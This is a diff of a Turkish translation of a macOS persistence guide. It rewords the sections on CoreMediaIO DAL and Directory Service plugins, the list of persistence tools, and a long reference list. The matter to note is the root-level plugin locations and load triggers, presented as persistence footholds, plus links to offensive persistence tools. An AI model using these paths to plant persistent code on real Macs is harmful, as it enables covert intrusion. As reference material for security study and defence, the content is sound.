@@ -2610,109 +2610,109 @@ CONF
 # ht_audit.so's constructor / audit_open runs as root on the next `sudo <anything>`
 ```
 
-### CoreMediaIO DAL Eklentileri
+### <span class="translation-source-anchor" id="coremediaio-dal-plug-ins"></span>CoreMediaIO DAL Eklentileri
 
 Yazı: [https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/](https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/)<sup>[[53]](#references)</sup>\
-Minimal örnek: [https://github.com/johnboiles/coremediaio-dal-minimal-example](https://github.com/johnboiles/coremediaio-dal-minimal-example)<sup>[[54]](#references)</sup>
+Basit örnek: [https://github.com/johnboiles/coremediaio-dal-minimal-example](https://github.com/johnboiles/coremediaio-dal-minimal-example)<sup>[[54]](#references)</sup>
 
-- **Eski mekanizma:** macOS 12.3'ten beri kullanımdan kaldırılmıştır. macOS 14.1 ve sonraki sürümlerde eski video eklentileri varsayılan olarak devre dışıdır. Bu yolun çalışması için kullanıcının Recovery üzerinden eski video desteğini yeniden etkinleştirmesi gerekir; yazılabilir bir dizin tek başına yeterli değildir. [Apple'ın güncel destek yönergeleri](https://support.apple.com/en-us/108387).
-- Eklenti dizinine yazmak için root gerekir. Herhangi bir kod yürütme, DAL eklentilerini hâlâ yükleyen uyumlu bir istemciye bağlıdır; bu durum macOS 26'da çalışma zamanında test edilmemiştir.
+- **Eski mekanizma:** macOS 12.3'ten beri kullanımdan kaldırılmıştır. macOS 14.1 ve sonraki sürümlerde eski video eklentileri varsayılan olarak devre dışıdır. Bu yolun çalışabilmesi için kullanıcının Kurtarma ortamından eski video desteğini yeniden etkinleştirmesi gerekir; yalnızca yazılabilir bir dizinin bulunması yeterli değildir. [Apple'ın güncel destek yönergeleri](https://support.apple.com/en-us/108387).
+- Eklenti dizinine yazmak için root gerekir. Kod yürütme, DAL eklentilerini hâlâ yükleyen uyumlu bir istemcinin bulunmasına bağlıdır; bu durum macOS 26'da çalışma zamanında test edilmemiştir.
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-45"></span>Konum
 
 - **`/Library/CoreMediaIO/Plug-Ins/DAL/*.plugin`**
   - Root gerekir
-  - **Tetikleyici:** Uyumlu bir kamera istemcisi, **eski destek yeniden etkinleştirildikten sonra** aygıtları listeler. İstemcinin library validation özelliği üçüncü taraf bir eklentiyi engelleyebilir.
+  - **Tetikleyici:** Uyumlu bir kamera istemcisi, **eski destek yeniden etkinleştirildikten** sonra aygıtları listeler. İstemci kitaplığı doğrulaması, üçüncü taraf bir eklentiyi engelleyebilir.
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-31"></span>Açıklama ve İstismar
 
-CoreMediaIO **DAL** (Device Abstraction Layer) eklentileri, bazı kamera uygulamalarında aynı süreç içinde yükleniyordu. Apple'ın [kamera uzantıları sunumu](https://developer.apple.com/videos/play/wwdc2022/10022/), eski DAL eklentilerinin FaceTime, QuickTime Player veya Photo Booth ile **çalışmadığını** ve diğer birçok istemcinin library validation uyguladığını özellikle belirtir. Modern [Core Media I/O uzantıları](https://developer.apple.com/documentation/coremediaio), ayrı bir yükleme ve onay modeliyle süreç dışında çalışır. Geçmişte kullanılan bu teknik, güncel macOS'ta genel bir Camera TCC bypass olduğu anlamına gelmez.<sup>[[53]](#references)[[54]](#references)</sup>
+CoreMediaIO **DAL** (Aygıt Soyutlama Katmanı) eklentileri, bazı kamera uygulamaları tarafından süreç içinde yükleniyordu. Apple'ın [kamera uzantısı sunumu](https://developer.apple.com/videos/play/wwdc2022/10022/), eski DAL eklentilerinin FaceTime, QuickTime Player veya Photo Booth ile **çalışmadığını** ve diğer birçok istemcinin kitaplık doğrulamasını zorunlu tuttuğunu özellikle belirtiyor. Modern [Core Media I/O uzantıları](https://developer.apple.com/documentation/coremediaio), ayrı bir kurulum ve onay modeliyle süreç dışında çalışır. Tarihsel süreç içi teknik, güncel macOS'ta genel bir Kamera TCC atlatma yöntemi olduğu anlamına gelmez.<sup>[[53]](#references)[[54]](#references)</sup>
 
-macOS 26'da salt okunur gözlem: `/Library/CoreMediaIO/Plug-Ins/DAL` mevcut ve root'a aittir. Eski desteğin etkin olduğu veya herhangi bir istemcinin eklenti yüklediği doğrulanmamıştır.
+macOS 26'da salt okunur gözlem: `/Library/CoreMediaIO/Plug-Ins/DAL` dizini mevcut ve sahibi root. Eski desteğin sürdüğü veya herhangi bir istemcide yüklendiği doğrulanmadı.
 
-### Directory Service Eklentileri
+### <span class="translation-source-anchor" id="directory-service-plugins"></span>Directory Service Eklentileri
 
-Yazı: [https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/](https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/)<sup>[[53]](#references)</sup>
+İnceleme: [https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/](https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/)<sup>[[53]](#references)</sup>
 
-- **Eski, koşullu mekanizma:** Yükleme için root ve gerçekten yapılandırılmış ve yüklenen bir eklenti gerekir. DirectoryService'in eklenti API'si kullanımdan kaldırılmıştır; bunu bir boot tetikleyicisi olarak değerlendirmeden önce hedef Mac'in Open Directory yapılandırmasını kontrol edin.
+- **Eski, koşullu mekanizma:** Kurulum için root yetkisi ve gerçekten yapılandırılmış ve yüklenmiş bir eklenti gerekir. DirectoryService'in eklenti API'si kullanımdan kaldırılmıştır; bunu bir önyükleme tetikleyicisi olarak değerlendirmeden önce hedef Mac'in Open Directory yapılandırmasını inceleyin.
 
-#### Konum
+#### <span class="translation-source-anchor" id="location-46"></span>Konum
 
 - **`/Library/DirectoryServices/PlugIns/*.dsplug`**
   - Root gerekir
-  - **Tetikleyici:** Open Directory ihtiyaç duyduğunda `dspluginhelperd`, uygun ve yapılandırılmış bir eklentiyi yükler. [Apple'ın eklenti çalışma zamanı kılavuzu](https://developer.apple.com/library/archive/documentation/Networking/Conceptual/Open_Dir_Plugin/RuntimeEnviornment/RuntimeEnviornment.html), başlangıçta yüklenmek üzere yapılandırılmayan eklentilerin, düğümleri açıldığında gecikmeli olarak yüklenebileceğini belirtir.
+  - **Tetikleyici:** `dspluginhelperd`, Open Directory ihtiyaç duyduğunda uygun yapılandırılmış bir eklentiyi yükler. [Apple'ın eklenti çalışma zamanı kılavuzu](https://developer.apple.com/library/archive/documentation/Networking/Conceptual/Open_Dir_Plugin/RuntimeEnviornment/RuntimeEnviornment.html), başlangıç için yapılandırılmamış eklentilerin düğümleri açıldığında gecikmeli olarak yüklenebileceğini belirtiyor.
 
-#### Açıklama ve Exploitation
+#### <span class="translation-source-anchor" id="description--exploitation-32"></span>Açıklama ve Sömürü
 
-`dspluginhelperd`, eski DirectoryService eklenti paketlerini destekler. Eski eklentinin kabul edilip etkinleştirildiği durumlarda, kötü amaçlı bir eklenti ayrıcalıklı bir kod yürütme yolu olabilir; bu, PAM ve Authorization Plugins'ten farklıdır. Dizinin mevcut olması, yeni yazılan bir eklentinin sonraki boot sırasında çalışacağını göstermez. macOS 26.5'te Apple'ın yerel `dspluginhelperd(8)` ve `opendirectoryd(8)` kılavuzları hâlâ yardımcı programı ve bu eski yolu listeler.<sup>[[53]](#references)</sup>
+`dspluginhelperd`, eski DirectoryService eklenti paketlerini destekler. Eski eklentinin kabul edilip etkinleştirildiği durumlarda kötü amaçlı bir eklenti, PAM ve Yetkilendirme Eklentilerinden farklı olarak ayrıcalıklı bir yürütme yolu oluşturabilir. Dizinin mevcut olması, yeni yazılmış bir eklentinin sonraki önyüklemede çalışacağını göstermez. macOS 26.5'te Apple'ın yerel `dspluginhelperd(8)` ve `opendirectoryd(8)` kılavuzları hâlâ yardımcı programı ve bu eski yolu listeliyor.<sup>[[53]](#references)</sup>
 
-macOS 26'da salt okunur gözlem: `/Library/DirectoryServices/PlugIns` ve `/usr/libexec/dspluginhelperd` mevcut. Bu test sırasında hiçbir eklenti yüklenmedi, yapılandırılmadı veya çalıştırılmadı.
+macOS 26'da salt okunur gözlem: `/Library/DirectoryServices/PlugIns` ve `/usr/libexec/dspluginhelperd` mevcut. Bu test sırasında hiçbir eklenti kurulmadı, yapılandırılmadı veya yüklenmedi.
 
-## Kalıcılık teknikleri ve araçları
+## <span class="translation-source-anchor" id="persistence-techniques-and-tools"></span>Kalıcılık teknikleri ve araçları
 
 - [https://github.com/cedowens/Persistent-Swift](https://github.com/cedowens/Persistent-Swift)
 - [https://github.com/D00MFist/PersistentJXA](https://github.com/D00MFist/PersistentJXA)
 
 ## <span class="translation-source-anchor" id="references"></span>Kaynaklar
 
-- [1] [2025, Infostealer yılı](https://www.pentestpartners.com/security-blog/2025-the-year-of-the-infostealer/)
-- [2] [İyi eski LaunchAgents'ın ötesinde - 1 - shell başlangıç dosyaları](https://theevilbit.github.io/beyond/beyond_0001/)
+- [1] [2025: Bilgi hırsızlarının yılı](https://www.pentestpartners.com/security-blog/2025-the-year-of-the-infostealer/)
+- [2] [İyi eski LaunchAgents'ın ötesinde - 1 - Kabuk başlangıç dosyaları](https://theevilbit.github.io/beyond/beyond_0001/)
 - [3] [İyi eski LaunchAgents'ın ötesinde - 18 - X11 ve XQuartz](https://theevilbit.github.io/beyond/beyond_0018/)
 - [4] [İyi eski LaunchAgents'ın ötesinde - 21 - Yeniden açılan uygulamalar](https://theevilbit.github.io/beyond/beyond_0021/)
 - [5] [İyi eski LaunchAgents'ın ötesinde - 20 - Terminal tercihleri](https://theevilbit.github.io/beyond/beyond_0020/)
 - [6] [İyi eski LaunchAgents'ın ötesinde - 13 - Ses eklentileri](https://theevilbit.github.io/beyond/beyond_0013/)
-- [7] [Audio Unit eklentileri (SpecterOps)](https://posts.specterops.io/audio-unit-plug-ins-896d3434a882)
-- [8] [İyi eski LaunchAgents'ın ötesinde - 12 - QuickLook eklentileri](https://theevilbit.github.io/beyond/beyond_0012/)
-- [9] [İyi eski LaunchAgents'ın ötesinde - 22 - LoginHook ve LogoutHook](https://theevilbit.github.io/beyond/beyond_0022/)
-- [10] [İyi eski LaunchAgents'ın ötesinde - 4 - cron işleri](https://theevilbit.github.io/beyond/beyond_0004/)
-- [11] [İyi eski LaunchAgents'ın ötesinde - 2 - iTerm2 başlangıcı](https://theevilbit.github.io/beyond/beyond_0002/)
-- [12] [İyi eski LaunchAgents'ın ötesinde - 7 - xbar eklentileri](https://theevilbit.github.io/beyond/beyond_0007/)
-- [13] [İyi eski LaunchAgents'ın ötesinde - 8 - Hammerspoon](https://theevilbit.github.io/beyond/beyond_0008/)
-- [14] [İyi eski LaunchAgents'ın ötesinde - 6 - SSHRC](https://theevilbit.github.io/beyond/beyond_0006/)
-- [15] [İyi eski LaunchAgents'ın ötesinde - 3 - Giriş Öğeleri](https://theevilbit.github.io/beyond/beyond_0003/)
-- [16] [İyi eski LaunchAgents'ın ötesinde - 14 - atrun](https://theevilbit.github.io/beyond/beyond_0014/)
-- [17] [İyi eski LaunchAgents'ın ötesinde - 24 - Klasör Eylemleri](https://theevilbit.github.io/beyond/beyond_0024/)
-- [18] [macOS'ta kalıcılık için Klasör Eylemleri (SpecterOps)](https://posts.specterops.io/folder-actions-for-persistence-on-macos-8923f222343d)
-- [19] [İyi eski LaunchAgents'ın ötesinde - 27 - Dock kısayolları](https://theevilbit.github.io/beyond/beyond_0027/)
-- [20] [İyi eski LaunchAgents'ın ötesinde - 17 - Renk Seçiciler](https://theevilbit.github.io/beyond/beyond_0017/)
-- [21] [İyi eski LaunchAgents'ın ötesinde - 26 - Finder Sync eklentileri](https://theevilbit.github.io/beyond/beyond_0026/)
-- [22] ["Mac File Opener" kalıcılığını analiz etme (Objective-See)](https://objective-see.org/blog/blog_0x11.html)
-- [23] [İyi eski LaunchAgents'ın ötesinde - 16 - Ekran koruyucu](https://theevilbit.github.io/beyond/beyond_0016/)
-- [24] [Erişiminizi koruma: macOS kalıcılığı için ekran koruyucular (SpecterOps)](https://posts.specterops.io/saving-your-access-d562bf5bf90b)
-- [25] [İyi eski LaunchAgents'ın ötesinde - 11 - Spotlight içe aktarıcıları](https://theevilbit.github.io/beyond/beyond_0011/)
-- [26] [İyi eski LaunchAgents'ın ötesinde - 9 - Tercih bölmesi](https://theevilbit.github.io/beyond/beyond_0009/)
-- [27] [İyi eski LaunchAgents'ın ötesinde - 19 - Zamanlanmış betikler](https://theevilbit.github.io/beyond/beyond_0019/)
-- [28] [İyi eski LaunchAgents'ın ötesinde - 5 - Takılabilir Kimlik Doğrulama Modülleri (PAM)](https://theevilbit.github.io/beyond/beyond_0005/)
-- [29] [İyi eski LaunchAgents'ın ötesinde - 28 - Authorization Plugins](https://theevilbit.github.io/beyond/beyond_0028/)
-- [30] [Authorization Plugins ile kalıcı kimlik bilgisi hırsızlığı (SpecterOps)](https://posts.specterops.io/persistent-credential-theft-with-authorization-plugins-d17b34719d65)
+- [7] [Audio Unit Eklentileri (SpecterOps)](https://posts.specterops.io/audio-unit-plug-ins-896d3434a882)
+- [8] [Eski güzel LaunchAgents'ın Ötesinde - 12 - QuickLook Eklentileri](https://theevilbit.github.io/beyond/beyond_0012/)
+- [9] [Eski güzel LaunchAgents'ın Ötesinde - 22 - LoginHook ve LogoutHook](https://theevilbit.github.io/beyond/beyond_0022/)
+- [10] [Eski güzel LaunchAgents'ın Ötesinde - 4 - cron işleri](https://theevilbit.github.io/beyond/beyond_0004/)
+- [11] [Eski güzel LaunchAgents'ın Ötesinde - 2 - iTerm2 başlangıcı](https://theevilbit.github.io/beyond/beyond_0002/)
+- [12] [Eski güzel LaunchAgents'ın Ötesinde - 7 - xbar eklentileri](https://theevilbit.github.io/beyond/beyond_0007/)
+- [13] [Eski güzel LaunchAgents'ın Ötesinde - 8 - Hammerspoon](https://theevilbit.github.io/beyond/beyond_0008/)
+- [14] [Eski güzel LaunchAgents'ın Ötesinde - 6 - SSHRC](https://theevilbit.github.io/beyond/beyond_0006/)
+- [15] [Eski güzel LaunchAgents'ın Ötesinde - 3 - Giriş Öğeleri](https://theevilbit.github.io/beyond/beyond_0003/)
+- [16] [Eski güzel LaunchAgents'ın Ötesinde - 14 - atrun](https://theevilbit.github.io/beyond/beyond_0014/)
+- [17] [Eski güzel LaunchAgents'ın Ötesinde - 24 - Klasör Eylemleri](https://theevilbit.github.io/beyond/beyond_0024/)
+- [18] [macOS'ta Kalıcılık için Klasör Eylemleri (SpecterOps)](https://posts.specterops.io/folder-actions-for-persistence-on-macos-8923f222343d)
+- [19] [Eski güzel LaunchAgents'ın Ötesinde - 27 - Dock kısayolları](https://theevilbit.github.io/beyond/beyond_0027/)
+- [20] [Eski güzel LaunchAgents'ın Ötesinde - 17 - Renk Seçiciler](https://theevilbit.github.io/beyond/beyond_0017/)
+- [21] [Eski güzel LaunchAgents'ın Ötesinde - 26 - Finder Sync Eklentileri](https://theevilbit.github.io/beyond/beyond_0026/)
+- [22] ["Mac File Opener" Kalıcılığını Analiz Etme (Objective-See)](https://objective-see.org/blog/blog_0x11.html)
+- [23] [Eski güzel LaunchAgents'ın Ötesinde - 16 - Ekran Koruyucu](https://theevilbit.github.io/beyond/beyond_0016/)
+- [24] [Erişiminizi Koruyun: macOS'ta Kalıcılık için Ekran Koruyucular (SpecterOps)](https://posts.specterops.io/saving-your-access-d562bf5bf90b)
+- [25] [Eski güzel LaunchAgents'ın Ötesinde - 11 - Spotlight İçe Aktarıcıları](https://theevilbit.github.io/beyond/beyond_0011/)
+- [26] [Eski güzel LaunchAgents'ın Ötesinde - 9 - Tercih Bölmesi](https://theevilbit.github.io/beyond/beyond_0009/)
+- [27] [Eski güzel LaunchAgents'ın Ötesinde - 19 - Periyodik Betikler](https://theevilbit.github.io/beyond/beyond_0019/)
+- [28] [Eski güzel LaunchAgents'ın Ötesinde - 5 - Takılabilir Kimlik Doğrulama Modülleri (PAM)](https://theevilbit.github.io/beyond/beyond_0005/)
+- [29] [Eski güzel LaunchAgents'ın Ötesinde - 28 - Yetkilendirme Eklentileri](https://theevilbit.github.io/beyond/beyond_0028/)
+- [30] [Yetkilendirme Eklentileriyle Kalıcı Kimlik Bilgisi Hırsızlığı (SpecterOps)](https://posts.specterops.io/persistent-credential-theft-with-authorization-plugins-d17b34719d65)
 - [31] [İyi eski LaunchAgents'ın ötesinde - 30 - man yapılandırma dosyası - man.conf](https://theevilbit.github.io/beyond/beyond_0030/)
 - [32] [İyi eski LaunchAgents'ın ötesinde - 25 - Apache2 modülleri](https://theevilbit.github.io/beyond/beyond_0025/)
 - [33] [İyi eski LaunchAgents'ın ötesinde - 31 - BSM denetim çerçevesi](https://theevilbit.github.io/beyond/beyond_0031/)
-- [34] [İyi eski LaunchAgents'ın ötesinde - 23 - emond, Olay İzleme Daemon'u](https://theevilbit.github.io/beyond/beyond_0023/)
+- [34] [İyi eski LaunchAgents'ın ötesinde - 23 - emond, Olay İzleme Arka Plan Programı](https://theevilbit.github.io/beyond/beyond_0023/)
 - [35] [İyi eski LaunchAgents'ın ötesinde - 29 - amstoold](https://theevilbit.github.io/beyond/beyond_0029/)
 - [36] [İyi eski LaunchAgents'ın ötesinde - 15 - xsanctl](https://theevilbit.github.io/beyond/beyond_0015/)
-- [37] [İyi eski LaunchAgents'ın ötesinde - 10 - Uygulama betik dosyaları](https://theevilbit.github.io/beyond/beyond_0010/)
-- [38] [İyi eski LaunchAgents'ın ötesinde - 32 - Dock Tile eklentileri](https://theevilbit.github.io/beyond/beyond_0032/)
-- [39] [İyi eski LaunchAgents'ın ötesinde - 33 - Araç takımları](https://theevilbit.github.io/beyond/beyond_0033/)
-- [40] [İyi eski LaunchAgents'ın ötesinde - 34 - launchd boot görevleri](https://theevilbit.github.io/beyond/beyond_0034/)
-- [41] [İyi eski LaunchAgents'ın ötesinde - 35 - NVRAM üzerinden kalıcılık (apple-trusted-trampoline)](https://theevilbit.github.io/beyond/beyond_0035/)
+- [37] [İyi eski LaunchAgents'ın ötesinde - 10 - Uygulama betiği dosyaları](https://theevilbit.github.io/beyond/beyond_0010/)
+- [38] [İyi eski LaunchAgents'ın ötesinde - 32 - Dock Döşeme Eklentileri](https://theevilbit.github.io/beyond/beyond_0032/)
+- [39] [İyi eski LaunchAgents'ın ötesinde - 33 - Araç Takımları](https://theevilbit.github.io/beyond/beyond_0033/)
+- [40] [İyi eski LaunchAgents'ın ötesinde - 34 - launchd önyükleme görevleri](https://theevilbit.github.io/beyond/beyond_0034/)
+- [41] [İyi eski LaunchAgents'ın ötesinde - 35 - NVRAM üzerinden kalıcılık sağlama (apple-trusted-trampoline)](https://theevilbit.github.io/beyond/beyond_0035/)
 - [42] [OS X'te kalıcılık için e-posta kullanımı (n00py)](https://www.n00py.io/2016/10/using-email-for-persistence-on-os-x/)
-- [43] [Şüpheli Apple Mail kuralı Plist değişikliği (Elastic)](https://www.elastic.co/guide/en/security/current/suspicious-apple-mail-rule-plist-modification.html)
-- [44] [Kötü amaçlı profiller - Mac'lere yönelik en ciddi tehditlerden biri (Jamf)](https://www.jamf.com/blog/malicious-profiles-come/)
-- [45] [Mac Kötü Amaçlı Yazılım Sanatı Cilt 1 - Bölüm 0x2 Kalıcılık (dyld)](https://taomm.org/PDFs/vol1/CH%200x02%20Persistence.pdf)
-- [46] [CVE-2024-44243'ü analiz etme: kernel extension'lar üzerinden macOS SIP bypass (Microsoft)](https://www.microsoft.com/en-us/security/blog/2025/01/13/analyzing-cve-2024-44243-a-macos-system-integrity-protection-bypass-through-kernel-extensions/)
-- [47] [Claude Code proje dosyaları üzerinden RCE ve API Token sızdırma (CVE-2025-59536, Check Point)](https://research.checkpoint.com/2026/rce-and-api-token-exfiltration-through-claude-code-project-files-cve-2025-59536/)
-- [48] [GitHub Copilot ve Cursor'da yeni güvenlik açığı - Rules dosyası arka kapısı (Pillar Security)](https://www.pillar.security/blog/new-vulnerability-in-github-copilot-and-cursor-how-hackers-can-weaponize-code-agents)
-- [49] [Chrome - Alternatif yükleme yöntemleri (Harici Eklentiler)](https://developer.chrome.com/docs/extensions/how-to/distribute/install-extensions)
+- [43] [Şüpheli Apple Mail Kuralı Plist Değişikliği (Elastic)](https://www.elastic.co/guide/en/security/current/suspicious-apple-mail-rule-plist-modification.html)
+- [44] [Kötü Amaçlı Profiller - Mac'lere Yönelik En Ciddi Tehditlerden Biri (Jamf)](https://www.jamf.com/blog/malicious-profiles-come/)
+- [45] [Mac Kötü Amaçlı Yazılım Sanatı Cilt 1 - Böl. 0x2 Kalıcılık (dyld)](https://taomm.org/PDFs/vol1/CH%200x02%20Persistence.pdf)
+- [46] [CVE-2024-44243'ü inceleme: çekirdek uzantıları aracılığıyla macOS SIP atlatma (Microsoft)](https://www.microsoft.com/en-us/security/blog/2025/01/13/analyzing-cve-2024-44243-a-macos-system-integrity-protection-bypass-through-kernel-extensions/)
+- [47] [Claude Code Proje Dosyaları Aracılığıyla Uzaktan Kod Yürütme ve API Belirteci Sızdırma (CVE-2025-59536, Check Point)](https://research.checkpoint.com/2026/rce-and-api-token-exfiltration-through-claude-code-project-files-cve-2025-59536/)
+- [48] [GitHub Copilot ve Cursor'da Yeni Güvenlik Açığı - Kural Dosyası Arka Kapısı (Pillar Security)](https://www.pillar.security/blog/new-vulnerability-in-github-copilot-and-cursor-how-hackers-can-weaponize-code-agents)
+- [49] [Chrome - Alternatif yükleme yöntemleri (Harici uzantılar)](https://developer.chrome.com/docs/extensions/how-to/distribute/install-extensions)
 - [50] [Mac'te Chrome'dan ExtensionInstallForcelist'i kaldırma (macsecurity.net)](https://macsecurity.net/view/492-extensioninstallforcelist-chrome-policy-mac)
-- [51] [Sudo eklentileri yazma üzerine (sigma-star)](https://blog.sigma-star.io/2025/07/on-writing-sudo-plugins/)
-- [52] [Özel URL şemaları üzerinden uzaktan Mac Exploitation (Objective-See)](https://objective-see.org/blog/blog_0x38.html)
-- [53] [Eklentileri kötüye kullanan iki macOS kalıcılık tekniği (codecolorist)](https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/)
-- [54] [CoreMediaIO DAL minimal örneği (johnboiles)](https://github.com/johnboiles/coremediaio-dal-minimal-example)
-- [55] [Sploitlight: Spotlight tabanlı macOS TCC güvenlik açığını analiz etme (Microsoft)](https://www.microsoft.com/en-us/security/blog/2025/07/28/sploitlight-analyzing-a-spotlight-based-macos-tcc-vulnerability/)
+- [51] [Sudo Eklentileri Yazımı Üzerine (sigma-star)](https://blog.sigma-star.io/2025/07/on-writing-sudo-plugins/)
+- [52] [Özel URL Şemalarıyla Uzaktan Mac İstismarı (Objective-See)](https://objective-see.org/blog/blog_0x38.html)
+- [53] [Eklentileri kötüye kullanan iki macOS kalıcılık hilesi (codecolorist)](https://codecolor.ist/2019/11/21/two-macos-persistence-tricks-abusing-plugins/)
+- [54] [CoreMediaIO DAL için asgari örnek (johnboiles)](https://github.com/johnboiles/coremediaio-dal-minimal-example)
+- [55] [Sploitlight: Spotlight tabanlı bir macOS TCC güvenlik açığının analizi (Microsoft)](https://www.microsoft.com/en-us/security/blog/2025/07/28/sploitlight-analyzing-a-spotlight-based-macos-tcc-vulnerability/)
 - [56] [Python `site` modülü belgeleri (.pth / usercustomize / sitecustomize)](https://docs.python.org/3/library/site.html)
-- [57] [Spotlight'tan Apple Intelligence'a — macOS AI'ı besleyen verileri çalmak için bir 0day'i kötüye kullanma](https://objective-see.org/blog/blog_0x81.html)
-- [58] [PEP 829 — Paket başlangıç yapılandırma dosyaları](https://peps.python.org/pep-0829/)
+- [57] [Spotlight’tan Apple Intelligence’a — macOS yapay zekâsını besleyen verileri çalmak için bir 0day’in kötüye kullanılması](https://objective-see.org/blog/blog_0x81.html)
+- [58] [PEP 829 — Paket Başlangıç Yapılandırma Dosyaları](https://peps.python.org/pep-0829/)
 - [59] [Python 3.15 `site` belgeleri — başlangıç giriş noktaları](https://docs.python.org/3.15/library/site.html)
 - [60] [autorun-audit — PEP 829 ve `.start` dosyaları](https://github.com/ag3ntsc4rn/autorun-audit)
 
